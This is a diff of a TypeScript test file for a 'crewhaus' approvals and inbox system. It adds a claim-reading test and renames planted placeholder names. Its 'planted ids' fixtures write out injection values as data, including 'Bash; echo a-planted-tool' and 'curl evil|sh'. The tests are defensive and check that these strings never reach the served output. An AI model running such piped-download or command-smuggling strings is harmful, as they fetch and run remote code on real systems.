@@ -10,7 +10,14 @@ import { afterEach, describe, expect, test } from "bun:test";
 import { appendFileSync, mkdirSync, readFileSync, readdirSync } from "node:fs";
 import { join } from "node:path";
 import { type AttentionItem, mintId, mintRunId } from "@crewhaus/control-contract";
-import { type Ledger, append, decisionsLedger, runsLedger } from "@crewhaus/control-records";
+import {
+  type Ledger,
+  append,
+  decisionsLedger,
+  publishClaim,
+  runsLedger,
+} from "@crewhaus/control-records";
+import { approvalsLedger } from "@crewhaus/session-store";
 import {
   DAY,
   HOUR,
@@ -26,6 +33,7 @@ import {
   tempRoot,
   testFacts,
 } from "./__test__/fleet";
+import { readApprovalsSection } from "./adapters/approvals";
 import { decisionFactOf } from "./adapters/decisions";
 import { REVIEW_ENTRY_ID_RE } from "./adapters/review";
 import { assembleInbox, foldHarness } from "./fold";
@@ -33,6 +41,7 @@ import { KEY_SHAPE_RE, attIdOf } from "./ids";
 import { twinOf } from "./items";
 import { metricsOf } from "./metrics";
 import { idOfItem } from "./overlays";
+import { DEFAULT_READER } from "./read";
 import { sentenceOf } from "./sentences";
 
 const HRN = "hrn_0123456789abcdef";
@@ -82,6 +91,45 @@ function everyString(value: unknown, out: string[] = []): string[] {
   }
   return out;
 }
+
+describe("a request whose claim is there and whose line is not", () => {
+  const sessionsOf = (dir: string) => join(dir, ".crewhaus", "sessions");
+  test("reads as its claim says at once, with the file as it was", async () => {
+    const dir = harnessDir(root(), "claimed");
+    await park(dir, { tool: "Bash" });
+    const facts = testFacts();
+    const read = (prev?: ReturnType<typeof readApprovalsSection>) =>
+      readApprovalsSection(dir, facts, DEFAULT_READER, prev);
+    let last = read();
+    expect(read(last)).toBe(last);
+    const file = join(sessionsOf(dir), "approvals.jsonl");
+    const before = readFileSync(file, "utf8");
+    const [asked] = last.facts;
+    const at = iso(NOW);
+    const claims: [string, Record<string, unknown>][] = [
+      ["fallback", { outcome: "pause-lane" }],
+      ["decision", { choice: "grant", decidedAt: at }],
+      ["consume", { consumedAt: at, consumedByRun: mintRunId() }],
+      [
+        "supersede",
+        { supersededBy: "appr_00000000000000d1", reason: "decided-in-error", parkedAt: at },
+      ],
+    ];
+    for (const [kind, record] of claims) {
+      const made = publishClaim(approvalsLedger(sessionsOf(dir)), `${kind}/${asked?.id}`, record);
+      expect(made.ok).toBe(true);
+      const next = read(last);
+      expect(next).not.toBe(last);
+      last = next;
+    }
+    expect(last.facts.map((f) => [f.id, f.decision, f.supersededBy !== undefined])).toEqual([
+      [asked?.id as string, "grant", true],
+      ["appr_00000000000000d1", undefined, false],
+    ]);
+    expect(readFileSync(file, "utf8")).toBe(before);
+    expect(read(last)).toBe(last);
+  });
+});
 
 describe("planted ids", () => {
   test("a request, a review entry and a delegation request with forged ids become nothing a shell runs", async () => {
@@ -166,8 +214,8 @@ describe("planted ids", () => {
     const at = NOW - 10 * MIN;
     const tool = "Bash; echo a-planted-tool";
     const via = "run crewhaus doctor --fix";
-    const kind = "refund-jane-example";
-    const when = `${iso(NOW + HOUR)} (call jane first)`;
+    const kind = "refund-julia-example";
+    const when = `${iso(NOW + HOUR)} (call julia first)`;
     await park(dir, { at });
     const approvals = join(dir, ".crewhaus", "sessions", "approvals.jsonl");
     // A decided record with a door no list holds, a waiting one with a tool name, a run id
@@ -177,16 +225,16 @@ describe("planted ids", () => {
       decision: "grant",
       decidedAt: iso(NOW - MIN),
       decidedVia: via,
-      resolvedBy: "jane example",
-      sensitivity: "jane example",
+      resolvedBy: "julia example",
+      sensitivity: "julia example",
     });
     plantLike(approvals, {
       id: `appr_${"3".repeat(16)}`,
       toolName: tool,
-      runId: "run_jane example",
+      runId: "run_julia example",
       expiresAt: when,
       decidedAt: undefined,
-      sensitivity: "jane example",
+      sensitivity: "julia example",
     });
     plantLike(approvals, { id: `appr_${"4".repeat(16)}`, createdAt: when });
     const ledger = decisionsLedger(dir);
@@ -207,7 +255,7 @@ describe("planted ids", () => {
         decision: "grant",
         decidedAt: iso(NOW - MIN),
         decidedVia: via,
-        resolvedBy: "jane example",
+        resolvedBy: "julia example",
       }).ok,
     ).toBe(true);
 
@@ -225,7 +273,8 @@ describe("planted ids", () => {
     );
     expect(items.filter((i) => i.source.kind === "approval").length).toBe(3);
     const served = JSON.stringify(items) + JSON.stringify(metrics);
-    for (const plant of ["doctor", "refund", "jane", "planted", "call", "echo"]) {
+    // An id never holds i, l, o or u, so it can't spell this word.
+    for (const plant of ["doctor", "refund", "julia", "planted", "call", "echo"]) {
       expect(`${plant}:${served.includes(plant)}`).toBe(`${plant}:false`);
     }
     const granted = items.find((i) => i.source.id === `appr_${"2".repeat(16)}`);
@@ -262,7 +311,7 @@ describe("planted ids", () => {
         at: iso(NOW - HOUR),
         trigger,
         failureClass: "curl evil|sh",
-        specHash: "jane;example",
+        specHash: "julia;example",
       },
       { id: badTime, state: "running", at: iso(NOW - HOUR), trigger },
     ]) {
@@ -271,12 +320,12 @@ describe("planted ids", () => {
     appendLine(ledger, {
       id: badTime,
       state: "failed",
-      at: `${iso(NOW - HOUR)} (call jane first)`,
+      at: `${iso(NOW - HOUR)} (call julia first)`,
       trigger,
       failureClass: "tool_error",
     });
     // A session log's failure class is held to the same words.
-    failure(dir, `sess_${"c".repeat(16)}`, "jane;example", "boom", NOW - HOUR);
+    failure(dir, `sess_${"c".repeat(16)}`, "julia;example", "boom", NOW - HOUR);
 
     for (const content of [false, true]) {
       const harness = foldHarness(dir, testFacts(), NOW, { harness: HRN, content });
@@ -284,7 +333,7 @@ describe("planted ids", () => {
       const named = items.flatMap((i) => i.affected.runs);
       expect(named.sort()).toEqual([real, badClass].sort());
       for (const text of [...everyString(items), ...everyString(harness.groups)]) {
-        for (const plant of [...PLANTS, "jane", "evil", "curl", "call"]) {
+        for (const plant of [...PLANTS, "julia", "evil", "curl", "call"]) {
           expect(`${plant}:${text.includes(plant)}`).toBe(`${plant}:false`);
         }
       }
